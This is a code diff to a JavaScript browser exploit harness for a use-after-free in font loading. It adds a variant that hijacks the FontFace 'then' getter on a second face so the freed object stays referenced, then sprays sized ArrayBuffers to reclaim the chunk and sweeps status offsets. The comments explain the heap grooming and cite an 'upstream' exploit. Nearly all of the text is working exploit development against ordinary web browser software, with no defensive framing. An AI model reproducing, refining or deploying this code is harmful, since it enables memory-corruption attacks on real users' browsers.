@@ -204,7 +204,7 @@
      is why upstream sprays exactly 0xb0 ArrayBuffers, one per hole. Delete
      nothing and the UAF chunk is the only free chunk of its class, so the
      first allocation of that class takes it. */
-  async function attemptPlan(plan, statusOff, timeoutMs, family, deleteFillers, scatter) {
+  async function attemptPlan(plan, statusOff, timeoutMs, family, deleteFillers, scatter, lazy) {
     var t0 = Date.now();
     var slots = [];
     var fired = false;
@@ -219,9 +219,11 @@
     var oldThen = hadThen ? Object.getOwnPropertyDescriptor(FontFace.prototype, "then") : null;
 
     try {
-      A = new FontFace("a", "local(" + fam + ")", { unicodeRange: "U+0041" });
-      document.fonts.add(A);
-      void A.loaded;
+      if (!lazy) {
+        A = new FontFace("a", "local(" + fam + ")", { unicodeRange: "U+0041" });
+        document.fonts.add(A);
+        void A.loaded;
+      }
 
       step("0a style");
       style = document.createElement("style");
@@ -245,7 +247,18 @@
       Object.defineProperty(FontFace.prototype, "then", {
         configurable: true,
         get: function () {
-          if (this === A && !fired) {
+          /* upstream fires this on A, the JS face, and frees B while the set is
+             paused waiting for A. that only works if the set collected B into
+             matchingFaces before awaiting A. firing it on B instead makes the
+             ordering irrelevant: the set is holding B when it asks B for its
+             then property, so the raw pointer is already in the array. */
+          var target = false;
+          try {
+            target = lazy ? String(this.family) === "b" : this === A;
+          } catch (e) {
+            target = false;
+          }
+          if (target && !fired) {
             fired = true;
             step("2 getter");
             try {
@@ -290,7 +303,9 @@
       });
 
       step("5 load");
-      var loaded = await withTimeout(document.fonts.load("1em a, b", "AB"), timeoutMs, "fonts.load");
+      var spec = lazy ? "1em b" : "1em a, b";
+      var text = lazy ? "B" : "AB";
+      var loaded = await withTimeout(document.fonts.load(spec, text), timeoutMs, "fonts.load");
       step("6 " + (loaded.timedOut ? "timeout" : loaded.ok ? "ok" : "reject") + " " + slots.length);
 
       if (hadThen) {
@@ -306,6 +321,7 @@
         statusOff: statusOff,
         free: !!deleteFillers,
         scatter: !!scatter,
+        lazy: !!lazy,
         fired: fired,
         firedError: firedError,
         timedOut: !!loaded.timedOut,
@@ -390,7 +406,7 @@
   function oneLine(r) {
     var s = "sizes=" + r.plan.length + " bufs=" + r.count +
       " free=" + (r.free ? "fillers" : "none") +
-      " mode=" + (r.scatter ? "scatter" : "clean") + " alloc=" + r.alloc +
+      " mode=" + (r.lazy ? "lazy" : r.scatter ? "scatter" : "clean") + " alloc=" + r.alloc +
       " status=0x" + r.statusOff.toString(16) +
       " fired=" + r.fired + " fonts=" + r.fontCount;
     if (r.timedOut) s += " TIMEOUT";
@@ -479,7 +495,7 @@
   var RUN = false;
 
   async function runMixed() {
-    var timeoutMs = intArg("stimeout", 1200);
+    var timeoutMs = intArg("stimeout", 5000);
     var status = hexArg("status", 0x7a);
 
     /* a second press in the same document stacks another leak on top of the
@@ -509,31 +525,33 @@
     log("");
     log("=== mixed sweep: " + MIX.length + " sizes, status=0x" + status.toString(16) + " ===");
     log("  dig=" + intArg("dig", 1) + " deep=" + intArg("deep", 24) +
-      " rounds=" + intArg("rounds", 2) + " fill=" + FILLER_RULES);
+      " rounds=" + intArg("rounds", 3) + " fill=" + FILLER_RULES);
 
     var steps = [
       /* clean, one buffer per class: the cheapest way to catch a free whose
          chunk is at the head of its size class. */
-      { free: false, per: intArg("dig", 1), scatter: false,
-        label: "clean, fillers kept" },
-      /* same trigger, but the status byte is written to every offset in the
-         buffer. if the struct really was freed and reclaimed, one of these
-         reads back as Success no matter where m_status lives -- and the ref
-         count tag says which size class took it. no sizeof needed. */
-      { free: false, per: intArg("dig", 1), scatter: true,
-        label: "scatter, fillers kept" },
-      /* upstream order: free the 32 filler faces too, then refill the holes. */
-      { free: true, per: intArg("deep", 24), scatter: false,
+      { free: false, per: intArg("dig", 1), scatter: false, lazy: false,
+        label: "clean, getter on A" },
+      /* the same spray, but the getter fires on B itself. B is then already in
+         the set's matching array when the rule is deleted, so the ordering of
+         collection cannot save the engine. */
+      { free: false, per: intArg("dig", 1), scatter: true, lazy: true,
+        label: "lazy, getter on B, scatter" },
+      /* scatter with the upstream getter, kept as the control. */
+      { free: false, per: intArg("dig", 1), scatter: true, lazy: false,
+        label: "scatter, getter on A" },
+      /* upstream order: free the filler faces too, then refill the holes. */
+      { free: true, per: intArg("deep", 24), scatter: false, lazy: false,
         label: "deep, fillers freed" }
     ];
-    var rounds = Math.max(1, Math.min(steps.length, intArg("rounds", 2)));
+    var rounds = Math.max(1, Math.min(steps.length, intArg("rounds", 3)));
 
     var hit = null;
     for (var round = 0; round < rounds; round++) {
       var step = steps[round];
       log("  round " + (round + 1) + ": " + step.label +
         ", " + step.per + " per size = " + (MIX.length * step.per) + " buffers");
-      var r = await attemptPlan(planOf(MIX, step.per), status, timeoutMs, fam, step.free, step.scatter);
+      var r = await attemptPlan(planOf(MIX, step.per), status, timeoutMs, fam, step.free, step.scatter, step.lazy);
       saveRun("mix-" + round, r);
       log("    " + oneLine(r));
       var fl = faceLines(r);
@@ -565,7 +583,7 @@
     var single = planOf([hit.size]);
     var cand = Math.min(STATUSES.length, intArg("cand", 4));
     for (var st = 0; st < cand; st++) {
-      var r2 = await attemptPlan(single, STATUSES[st], Math.max(timeoutMs, 1500), fam, step.free, false);
+      var r2 = await attemptPlan(single, STATUSES[st], Math.max(timeoutMs, 1500), fam, step.free, false, step.lazy);
       saveRun("st-0x" + STATUSES[st].toString(16), r2);
       log("  status 0x" + STATUSES[st].toString(16) + ": " + oneLine(r2));
       if (isWin(r2)) {
